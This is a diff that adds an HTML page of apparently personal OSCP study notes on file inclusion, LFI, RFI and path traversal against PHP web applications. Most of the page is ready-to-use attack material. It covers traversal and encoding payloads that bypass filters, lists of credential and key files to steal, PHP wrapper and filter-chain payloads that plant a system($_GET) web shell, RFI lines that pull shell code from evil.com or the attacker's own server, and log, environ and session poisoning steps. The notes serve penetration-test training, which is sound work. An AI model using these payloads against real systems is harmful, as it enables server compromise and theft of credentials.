@@ -1,0 +1,548 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>File Inclusion — LFI · RFI · Path Traversal</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">LF<span>I</span></div>
+  <span class="tag">File inclusion · LFI · RFI · path traversal</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <div class="chips">
+    <span class="chip on" data-cat="">All</span>
+    <span class="chip" data-cat="traversal">Traversal</span>
+    <span class="chip" data-cat="lfi">LFI</span>
+    <span class="chip" data-cat="bypass">Bypass</span>
+    <span class="chip" data-cat="wrappers">Wrappers</span>
+    <span class="chip" data-cat="rfi">RFI</span>
+    <span class="chip" data-cat="rce">RCE</span>
+  </div>
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>File Inclusion — LFI · RFI · Path Traversal</h1>
+    <div class="sub">Notes · from reading to RCE</div>
+    <div class="meta">Aleix Pascual · Web module · OSCP</div>
+  </div>
+  <div id="content">
+<h1 id="intro">What it is and the three vectors</h1>
+<p>File inclusion is when the app uses a value <strong>you control</strong> to load or include a resource. It starts as a simple "read me this file" and, chained well, ends in code execution and a shell.</p>
+<p>On an engagement / OSCP you're after two things:</p>
+<ul>
+<li><strong>Recon uplift</strong> — read config, source code, credentials, SSH keys, logs.</li>
+<li><strong>Direct RCE</strong> — make the server run your code.</li>
+</ul>
+<p>The three vectors:</p>
+<table>
+<thead>
+<tr>
+<th>Vector</th>
+<th>What you get</th>
+<th>Requirement</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Path Traversal</strong></td>
+<td>Break out of the allowed directory by manipulating the path. Read (or write) elsewhere. The most common and versatile.</td>
+<td>Control of the path</td>
+</tr>
+<tr>
+<td><strong>LFI</strong></td>
+<td>Include/execute a <strong>local</strong> file that wasn't meant to run in that context.</td>
+<td>Path control + the app includes the file</td>
+</tr>
+<tr>
+<td><strong>RFI</strong></td>
+<td>Include a <strong>remote</strong> file you control → the server fetches your code and runs it.</td>
+<td><code>allow_url_include = On</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><strong>Split the two primitives.</strong> Before forcing anything, isolate: <strong>1)</strong> what can I read? (file read) <strong>2)</strong> what paths can I manipulate? (path control). Test them separately — that tells you whether you're on traversal, LFI, or a dead end.</p>
+</blockquote>
+<p>Not every endpoint is a file. <code>?page=home</code> may map to <code>include("pages/home.php")</code>, but it may also be a router that never touches disk. If breaking out of the path changes nothing, there's no primitive.</p>
+<h1 id="detection">Finding the injection point</h1>
+<p>Any parameter that loads a resource is a candidate. Check <strong>GET, POST, cookies and headers</strong>, not just the query string.</p>
+<pre><code><span class="ln"><span class="c-cmt"># Common vulnerable parameter names</span></span><span class="ln">?file=    ?page=    ?template=   ?lang=    ?path=    ?view=</span><span class="ln">?doc=     ?include= ?folder=     ?root=    ?pg=      ?style=</span><span class="ln">?pdf=     ?download= ?action=    ?url=     ?content= ?document=</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="confirm-path-control">Confirm path control</h2>
+<p>Don't start with <code>/etc/shadow</code> (needs root). Confirm with something you <strong>know</strong> exists in the app tree: a JS, a CSS, the index itself.</p>
+<pre><code><span class="ln"><span class="c-cmt"># Known &quot;fixed&quot; file, climbing levels until it's returned</span></span><span class="ln">../js/login.js</span><span class="ln">../../js/login.js</span><span class="ln">../../../js/login.js        # when it renders, you control the path</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>For arbitrary read, confirm with <code>/etc/passwd</code> (world-readable):</p>
+<pre><code><span class="ln">../../../../etc/passwd      # every user can read it; ideal to confirm</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="force-an-error-to-leak-the-absolute-path">Force an error to leak the absolute path</h2>
+<p>If you trigger a warning, PHP usually leaks the <strong>absolute path</strong> you're in. How to break it:</p>
+<pre><code><span class="ln"><span class="c-cmt"># Break the value the parameter expects</span></span><span class="ln">?page=                      # empty value</span><span class="ln">?page=nonexistent_zzz       # nonexistent path</span><span class="ln">?page=php://filter/xxx      # malformed wrapper</span><span class="ln">?page=%ff%fe                # invalid bytes</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Break the protocol / request</span></span><span class="ln"><span class="c-cmt"># - unsupported method, invalid header</span></span><span class="ln"><span class="c-cmt"># - duplicate parameter:  ?page=home&amp;page=home</span></span><span class="ln"><span class="c-cmt"># - double-encode a required char</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<p><code>Warning: include(...): failed to open stream</code> hands you <code>/var/www/html/...</code>; from there you count how many <code>../</code> you need.</p>
+<h1 id="sink">Read or execute? Fingerprint the sink</h1>
+<p>Whether you can reach RCE depends on the PHP function behind the parameter. Find out before wasting time chasing a shell that isn't there.</p>
+<ul>
+<li><code>include</code> / <code>require</code> / <code>include_once</code> / <code>require_once</code> — the file is <strong>executed</strong> as PHP → RCE is on the table (log poisoning, wrappers, session, upload).</li>
+<li><code>readfile</code> / <code>file_get_contents</code> / <code>fopen</code> / <code>show_source</code> / <code>highlight_file</code> — the file is only <strong>read and printed</strong> → file disclosure, no code runs.</li>
+</ul>
+<pre><code><span class="ln"><span class="c-cmt"># Aim the param at a .php you know, then look at the OUTPUT:</span></span><span class="ln">?page=index.php</span><span class="ln"><span class="c-cmt">#   -&gt; you get the RENDERED page    =&gt; include()/require()          =&gt; RCE possible</span></span><span class="ln"><span class="c-cmt">#   -&gt; you get RAW PHP source        =&gt; readfile()/file_get_contents =&gt; read only</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Even on a read-only sink you still win: source disclosure with <code>php://filter</code>, config and SSH keys, SSRF — and <code>php://filter</code> + <code>convert.iconv</code> (CVE-2024-2961) can reach RCE with no <code>include</code> at all.</p>
+<blockquote>
+<p><strong>The RCE chains in this doc are PHP-specific.</strong> Log poisoning, <code>/proc/self/environ</code>, sessions and the <code>data://</code>/<code>input</code> wrappers all rely on PHP <em>including</em> the file. On Java / Node / Python / .NET, file inclusion is usually read-only — you still get secrets and SSRF, but not log-poisoning RCE.</p>
+</blockquote>
+<h1 data-cat="traversal" id="traversal">Path traversal</h1>
+<p>Break out of the intended directory with <code>../</code> (Linux) or <code>..\</code> (Windows). Filters/WAFs sometimes normalize, so you keep many variants.</p>
+<pre><code><span class="ln"><span class="c-cmt"># Basic</span></span><span class="ln">../../../etc/passwd</span><span class="ln">..\..\..\windows\win.ini             # Windows</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Absolute path (no traversal sequences; for filters that only look for ../)</span></span><span class="ln">/etc/passwd</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Required &quot;base folder&quot;: the filter wants it to start in the allowed dir</span></span><span class="ln">/var/www/images/../../../etc/passwd  # starts right, then breaks out</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Null byte: the filter appends a fixed extension (.png) -&gt; cut it off (PHP &lt; 5.3.4)</span></span><span class="ln">../../../etc/passwd%00.png</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Tomcat-style segment that normalizes to ../</span></span><span class="ln">/whatever/..;/..;/..;/etc/passwd</span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>Windows vs Linux</strong> — Windows: root <code>C:\</code>, separator <code>\</code> (the framework usually normalizes <code>/</code>), usually case-insensitive. Linux: root <code>/</code>, separator <code>/</code>, <strong>case-sensitive</strong>.</p>
+<h1 data-cat="lfi" id="lfi">LFI — files worth reading</h1>
+<p>If you have read but not RCE yet, go for credentials, config and recon leads.</p>
+<h2 id="linux">Linux</h2>
+<table>
+<thead>
+<tr>
+<th>Path</th>
+<th>What you get</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/etc/passwd</code></td>
+<td>Users, UID/GID, home and shell. Confirms the LFI.</td>
+</tr>
+<tr>
+<td><code>/etc/shadow</code></td>
+<td>Password hashes (needs root to read).</td>
+</tr>
+<tr>
+<td><code>/home/&lt;user&gt;/.ssh/id_rsa</code></td>
+<td>Private key → SSH in as that user.</td>
+</tr>
+<tr>
+<td><code>/etc/hosts</code></td>
+<td>Internal hosts and domains.</td>
+</tr>
+<tr>
+<td><code>/etc/crontab</code></td>
+<td>Scheduled tasks; look for root scripts and writable paths.</td>
+</tr>
+<tr>
+<td><code>/proc/version</code></td>
+<td>Kernel version → local exploits.</td>
+</tr>
+<tr>
+<td><code>/proc/self/environ</code></td>
+<td>Process env vars (sometimes logs the User-Agent → poisoning).</td>
+</tr>
+<tr>
+<td><code>/proc/self/cmdline</code> · <code>/proc/self/fd/N</code></td>
+<td>Process cmdline / open file descriptors (logs, sockets).</td>
+</tr>
+<tr>
+<td><code>/var/www/html/config.php</code></td>
+<td>DB creds, API keys, app secrets.</td>
+</tr>
+<tr>
+<td><code>/var/lib/tomcat*/conf/tomcat-users.xml</code></td>
+<td>Tomcat creds (<code>manager</code>/<code>admin</code> roles).</td>
+</tr>
+<tr>
+<td><code>/var/log/apache2/access.log</code></td>
+<td>Requests, User-Agents; confirms LFI and enables log poisoning.</td>
+</tr>
+<tr>
+<td><code>/var/log/nginx/access.log</code></td>
+<td>Same, for nginx deployments.</td>
+</tr>
+<tr>
+<td><code>/var/log/auth.log</code></td>
+<td>SSH/sudo logins; users, IPs, leaked creds.</td>
+</tr>
+<tr>
+<td><code>/var/lib/php/sessions/sess_&lt;PHPSESSID&gt;</code></td>
+<td>PHP session file → session poisoning / hijacking.</td>
+</tr>
+<tr>
+<td><code>/var/mail/&lt;user&gt;</code> · <code>/var/spool/mail/&lt;user&gt;</code></td>
+<td>Mailboxes (mail-log poisoning).</td>
+</tr>
+<tr>
+<td><code>php.ini</code>, <code>/etc/apache2/apache2.conf</code></td>
+<td>Config: log paths, <code>allow_url_include</code>, <code>disable_functions</code>, <code>open_basedir</code>.</td>
+</tr>
+</tbody>
+</table>
+<h2 id="windows">Windows</h2>
+<table>
+<thead>
+<tr>
+<th>Path</th>
+<th>What you get</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>C:\Windows\win.ini</code></td>
+<td>Classic file to confirm read.</td>
+</tr>
+<tr>
+<td><code>C:\Windows\System32\drivers\etc\hosts</code></td>
+<td>Internal hosts.</td>
+</tr>
+<tr>
+<td><code>C:\Windows\Panther\Unattend.xml</code></td>
+<td>Unattended install: AutoLogon, cleartext/base64 creds.</td>
+</tr>
+<tr>
+<td><code>C:\Windows\Panther\Unattended.xml</code></td>
+<td>Variant of the above.</td>
+</tr>
+<tr>
+<td><code>C:\Windows\Repair\SAM</code> + <code>C:\Windows\Repair\system</code></td>
+<td>SAM copy + SYSTEM hive → NTLM hashes for offline crack.</td>
+</tr>
+<tr>
+<td><code>C:\Users\Administrator\NTUser.dat</code></td>
+<td>Executed paths, connections, stored creds.</td>
+</tr>
+<tr>
+<td><code>C:\xampp\apache\logs\access.log</code></td>
+<td>Apache logs on XAMPP (log poisoning).</td>
+</tr>
+<tr>
+<td><code>C:\xampp\php\php.ini</code></td>
+<td>PHP config.</td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>When the loot isn't from the OS but from <strong>your stack</strong> (Tomcat, Laravel, WordPress…), look up the config-file format on GitHub if it's open source, or fuzz common paths.</p>
+</blockquote>
+<h1 data-cat="bypass" id="bypass">Filter bypass</h1>
+<p>The trick: break out of the directory <strong>and</strong> dodge the filter. Many filters validate <strong>before</strong> decoding/normalizing, so you send the pattern encoded and the server reconstructs it afterwards.</p>
+<table>
+<thead>
+<tr>
+<th>Filter</th>
+<th>Bypass</th>
+<th>Example</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Strips <code>../</code> once (non-recursive)</td>
+<td>Nested</td>
+<td><code>....//....//etc/passwd</code></td>
+</tr>
+<tr>
+<td>Text filter on <code>../</code></td>
+<td>URL encoding</td>
+<td><code>%2e%2e%2f</code></td>
+</tr>
+<tr>
+<td>Validates before decoding</td>
+<td>Double encoding</td>
+<td><code>%252e%252e%252f</code></td>
+</tr>
+<tr>
+<td>WAF matches literal <code>../</code></td>
+<td>UTF-8 overlong</td>
+<td><code>%c0%ae%c0%ae/</code></td>
+</tr>
+<tr>
+<td>Blocks traversal</td>
+<td>Absolute path</td>
+<td><code>/etc/passwd</code></td>
+</tr>
+<tr>
+<td>Appends fixed suffix (<code>.php</code>)</td>
+<td>Null byte (legacy)</td>
+<td><code>...passwd%00</code></td>
+</tr>
+</tbody>
+</table>
+<pre><code><span class="ln"><span class="c-cmt"># Nested (survives a single ../ strip and collapsed repeated slashes)</span></span><span class="ln">....//....//etc/passwd</span><span class="ln">..///////..////..//////etc/passwd</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Encoding (filter validates before decoding)</span></span><span class="ln">%2e%2e%2f                                    # ../</span><span class="ln">%2e%2e%2fetc%2fpasswd</span><span class="ln">%252e%252e%252fetc%252fpasswd                # double encoding</span><span class="ln">%252e%252e%252fetc%252fpasswd%00             # + null byte</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># UTF-8 overlong (old / WAF bypass)</span></span><span class="ln">%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd</span><span class="ln">..%c0%af         # ../        ..%ef%bc%8f    # ../ (fullwidth)</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Encoded backslash interleaved</span></span><span class="ln">/%5C../%5C../%5C../%5C../%5C../%5C../etc/passwd</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Path truncation (PHP &lt; 5.3: pad so the .php suffix is cut off)</span></span><span class="ln">../../../etc/passwd/./././././././.[ADD MORE]</span><span class="ln">../../../etc/passwd..................[ADD MORE]</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Combine: encoding <strong>+</strong> nesting, in case the filter removes a first <code>../</code>.</p>
+<h1 data-cat="wrappers" id="wrappers">PHP wrappers</h1>
+<p>A wrapper is an envelope that runs a function over the resource. Use them to read code without running it, or to feed your own code in.</p>
+<h2 id="phpfilter-read-source">php://filter — read source</h2>
+<p>Returns the file Base64-encoded <strong>without executing it</strong>. Decode offline and hunt secrets. Always base64: reading a <code>.php</code> raw gets parsed and you see nothing.</p>
+<pre><code><span class="ln"><span class="c-cmt"># Read a .php source (creds, auth logic, more include())</span></span><span class="ln">php://filter/convert.base64-encode/resource=config.php</span><span class="ln">php://filter/convert.base64-encode/resource=index.php</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># With traversal inside resource</span></span><span class="ln">php://filter/convert.base64-encode/resource=../../../../etc/passwd</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># ROT13 instead of base64</span></span><span class="ln">php://filter/read=string.rot13/resource=index.php</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Filter chains (to evade or transform):</p>
+<pre><code><span class="ln"><span class="c-cmt">// Chain several filters over /etc/passwd</span></span><span class="ln">echo file_get_contents(&quot;php://filter/read=string.toupper|string.rot13|string.tolower/resource=file:///etc/passwd&quot;);</span><span class="ln">echo file_get_contents(&quot;php://filter/convert.base64-encode|convert.base64-decode/resource=file:///etc/passwd&quot;);</span><span class="ln">echo file_get_contents(&quot;php://filter/zlib.deflate/convert.base64-encode/resource=file:///etc/passwd&quot;);</span><span class="ln"><span class="c-cmt">// Other useful conversions: convert.iconv.utf-8.utf-16le , string.strip_tags , dechunk</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="data-and-phpinput-feed-code-in">data:// and php://input — feed code in</h2>
+<p>Need <code>allow_url_include = On</code>. These are "self-contained RFI": no hosting required.</p>
+<pre><code><span class="ln"><span class="c-cmt"># data:// with the payload base64 (= &lt;?php system($_GET['cmd']); ?&gt;)</span></span><span class="ln">data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+&amp;cmd=id</span><span class="ln">data://text/plain,&lt;?php system($_GET['cmd']); ?&gt;&amp;cmd=id</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># php://input: code goes in the POST BODY</span></span><span class="ln">?page=php://input&amp;cmd=id</span><span class="ln"><span class="c-cmt"># body:  &lt;?php system($_GET['cmd']); ?&gt;</span></span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># expect:// (if the extension is enabled)</span></span><span class="ln">expect://id</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="filter-chain-rce-no-writable-file">Filter chain → RCE (no writable file)</h2>
+<p>The modern flagship: generate a chained <code>php://filter</code> that <strong>builds</strong> your payload byte by byte. No log, no upload, no writable file needed.</p>
+<pre><code><span class="ln"><span class="c-cmt"># github.com/synacktiv/php_filter_chain_generator</span></span><span class="ln">python3 php_filter_chain_generator.py --chain '&lt;?php system($_GET[&quot;cmd&quot;]); ?&gt;'</span><span class="ln"><span class="c-cmt"># prints a huge php://filter/convert.iconv.*|...|resource=php://temp string</span></span><span class="ln"><span class="c-cmt"># drop it in the vulnerable parameter and append &amp;cmd=id</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p><strong>Modern (CVE-2024-2961):</strong> chaining <code>convert.iconv</code> filters in <code>php://filter</code> triggers a glibc heap overflow → RCE <strong>even on a <code>readfile()</code>/<code>file_get_contents()</code> sink</strong>, with no <code>include</code> needed. Tooling: ambionics <code>wrapwrap</code> + the iconv exploit. This is the go-to when you have a read-only filter primitive and no way to include.</p>
+</blockquote>
+<h2 id="archive-misc-wrappers">Archive &amp; misc wrappers</h2>
+<pre><code><span class="ln"><span class="c-cmt"># zip:// — upload a zip renamed (shell.jpg) with shell.php inside</span></span><span class="ln">zip://shell.jpg%23shell.php          # %23 = #</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># phar:// — stub runs on deserialization</span></span><span class="ln"><span class="c-cmt"># $phar-&gt;setStub('&lt;?php __HALT_COMPILER(); system(&quot;ls&quot;); ?&gt;');</span></span><span class="ln">phar://shell.jpg/test.txt</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># rar:// — same idea, needs the rar extension</span></span><span class="ln">rar://shell.jpg%23shell.php</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># compress.zlib:// — read gzipped content (e.g. rotated logs)</span></span><span class="ln">compress.zlib:///var/log/apache2/access.log.1</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># glob:// — directory listing through sinks like opendir()</span></span><span class="ln">glob:///var/www/html/*.php</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># ssh2.exec:// — RCE if the ssh2 extension is loaded</span></span><span class="ln">ssh2.exec://user:pass@127.0.0.1/id</span><span class="ln blank">&nbsp;</span></code></pre>
+<h1 data-cat="rfi" id="rfi">RFI</h1>
+<p>If <code>include()</code>/<code>require()</code> accept a URL, you load your own <code>.php</code> and the server runs it. Heavily mitigated today (<code>allow_url_include = Off</code> by default since PHP 5), but it shows up in OSCP.</p>
+<pre><code><span class="ln"><span class="c-cmt"># 1) On your box: serve the payload</span></span><span class="ln">echo '&lt;?php system($_GET[&quot;c&quot;]); ?&gt;' &gt; shell.txt</span><span class="ln">python3 -m http.server 8000</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 2) On the target</span></span><span class="ln">?page=http://&lt;YOUR_IP&gt;:8000/shell.txt&amp;c=id</span><span class="ln">?page=http://evil.com/shell.txt%00                 # legacy null byte</span><span class="ln">?page=http:%252f%252fevil.com%252fshell.txt        # double encoding</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Requirement: allow_url_include = On  (and allow_url_fopen = On)</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>SMB/UNC bypass on Windows</strong> — even with <code>allow_url_include</code> Off, Windows can include over SMB:</p>
+<pre><code><span class="ln"><span class="c-cmt"># Share shell.php on an open share and:</span></span><span class="ln">?page=\\10.0.0.1\share\shell.php</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>If external URLs are filtered, fall back to <code>data://</code> or <code>php://input</code> (see Wrappers) — same RCE, no outbound connection.</p>
+<h1 data-cat="rce" id="rce">From reading to RCE</h1>
+<p>Reading is nice, but the prize is execution. LFI escalates to RCE if you get PHP to include a local file <strong>whose content you control</strong>. Main paths:</p>
+<ul>
+<li><strong>Log poisoning</strong> — inject PHP into web / SSH / mail logs, then include the log.</li>
+<li><strong><code>/proc/self/environ</code></strong> — if the process env records the User-Agent, drop PHP there.</li>
+<li><strong>Session poisoning</strong> — control data the app stores in the PHP session file, then include it.</li>
+<li><strong>File upload + LFI</strong> — upload a controlled file (e.g. a polyglot image with PHP), find its path, include it.</li>
+<li><strong>Wrappers</strong> — <code>data://</code>, <code>php://input</code>, filter-chain: RCE with no writable file (see Wrappers).</li>
+</ul>
+<h2 id="log-poisoning-the-usual-way">Log poisoning (the usual way)</h2>
+<p>Logs record everything that went through the URL and headers. Inject PHP into something that lands in the log, then include the log → it executes.</p>
+<pre><code><span class="ln"><span class="c-cmt"># 1) Poison the access log with a malicious User-Agent</span></span><span class="ln">curl http://target/ -H 'User-Agent: &lt;?php system($_GET[&quot;c&quot;]); ?&gt;'</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 2) Include the log and run commands</span></span><span class="ln">?page=/var/log/apache2/access.log&amp;c=id</span><span class="ln">?page=/var/log/nginx/access.log&amp;c=id</span><span class="ln">?page=....//....//....//var/log/apache2/access.log&amp;c=id   # if there's a filter</span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>auth.log (SSH).</strong> The login attempt stores the username in <code>/var/log/auth.log</code>. If the username is PHP, include it:</p>
+<pre><code><span class="ln">ssh '&lt;?php system($_GET[&quot;c&quot;]);?&gt;'@&lt;TARGET&gt;     # login fails, but it's logged</span><span class="ln">?page=/var/log/auth.log&amp;c=id</span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>mail.</strong> Send a message with PHP in the body/subject, then read the mailbox:</p>
+<pre><code><span class="ln">?page=/var/mail/www-data&amp;c=id</span><span class="ln">?page=/var/spool/mail/www-data&amp;c=id</span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p><strong>Before poisoning, confirm the log is readable</strong> by the service user (<code>www-data</code>) and there's no <code>open_basedir</code>. Many deployments no longer expose logs to www-data — check first.</p>
+</blockquote>
+<h2 id="procselfenviron">/proc/self/environ</h2>
+<p>If the environment records attacker-controlled data (classically the User-Agent), poison it and include <code>environ</code>:</p>
+<pre><code><span class="ln">curl http://target/?page=../../../proc/self/environ \</span><span class="ln">     -H 'User-Agent: &lt;?php system($_GET[&quot;c&quot;]); ?&gt;' --get --data-urlencode 'c=id'</span><span class="ln"><span class="c-cmt"># also worth trying: /proc/self/fd/0..N  (points at open logs/sockets)</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="session-poisoning">Session poisoning</h2>
+<pre><code><span class="ln"><span class="c-cmt"># The session file stores values you control (a username, a theme...)</span></span><span class="ln"><span class="c-cmt"># 1) Put PHP into a value the app persists in $_SESSION</span></span><span class="ln"><span class="c-cmt"># 2) Include your session (path varies by distro):</span></span><span class="ln">?page=/var/lib/php/sessions/sess_&lt;PHPSESSID&gt;&amp;c=id</span><span class="ln">?page=/var/lib/php5/sess_&lt;PHPSESSID&gt;&amp;c=id</span><span class="ln">?page=/tmp/sess_&lt;PHPSESSID&gt;&amp;c=id</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># No-login variant: PHP_SESSION_UPLOAD_PROGRESS</span></span><span class="ln"><span class="c-cmt"># POST a multipart upload with session.upload_progress.enabled=On and put PHP</span></span><span class="ln"><span class="c-cmt"># in the PHP_SESSION_UPLOAD_PROGRESS field -&gt; it lands in the session file -&gt; include it.</span></span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="file-upload-lfi">File upload + LFI</h2>
+<p>If anything lets you upload (avatar, attachment), the file becomes your writable payload.</p>
